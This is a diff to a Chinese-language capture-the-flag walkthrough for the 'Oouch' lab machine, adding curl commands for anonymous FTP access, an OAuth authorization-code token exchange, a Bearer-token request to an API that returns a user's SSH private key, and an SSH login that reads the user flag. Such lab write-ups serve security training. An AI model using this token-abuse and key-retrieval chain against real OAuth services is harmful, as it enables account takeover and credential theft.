@@ -22,9 +22,10 @@ $ printf '%s consumer.oouch.htb authorization.oouch.htb\n' '<靶机IP>' | sudo t
 
 随后访问 `http://consumer.oouch.htb:5000/` 和 `http://authorization.oouch.htb:8000/`。不要只用 IP 访问：OAuth 的回调地址包含主机名和端口，主机名不匹配会导致回调与已注册的 redirect URI 不一致。
 
-匿名 FTP 只提供架构线索，不直接给出凭据：
+匿名 FTP 只提供架构线索，不直接给出凭据。用 curl 读取项目说明：
 
-~~~text
+~~~bash
+$ curl --fail --user 'anonymous:anonymous' ftp://<靶机IP>/project.txt
 Flask -> Consumer
 Django -> Authorization Server
 ~~~
@@ -113,6 +114,23 @@ http://authorization.oouch.htb:8000/oauth/authorize/?client_id=<客户端ID>&res
 
 使用该授权码和客户端凭据向 `/oauth/token/` 发起 Authorization Code 交换，再携带返回的 Bearer Token 请求：
 
+~~~bash
+$ curl --user '<客户端ID>:<客户端密钥>' \
+  --data 'grant_type=authorization_code' \
+  --data 'code=<授权码>' \
+  --data 'redirect_uri=<注册时的回调地址>' \
+  http://authorization.oouch.htb:8000/oauth/token/
+~~~
+
+将响应中的 `access_token` 用于资源请求：
+
+~~~bash
+$ curl --header 'Authorization: Bearer <access_token>' \
+  http://authorization.oouch.htb:8000/api/get_ssh/
+~~~
+
+也可以把请求写成原始 HTTP：
+
 ~~~http
 GET /api/get_ssh/ HTTP/1.1
 Host: authorization.oouch.htb:8000
@@ -124,6 +142,8 @@ Authorization: Bearer <access_token>
 ~~~bash
 $ chmod 600 qtc_id_rsa
 $ ssh -i qtc_id_rsa qtc@<靶机IP>
+$ cat /home/qtc/user.txt
+<User Flag>
 ~~~
 
 登录后，qtc 可以读取自己的用户 Flag。CI 使用从真实 OAuth API 返回的私钥完成 SSH 公钥认证，并通过 SSH 命令读取用户 Flag，与版本 Manifest 比较；不会通过容器内直接读取用户文件冒充玩家路径。
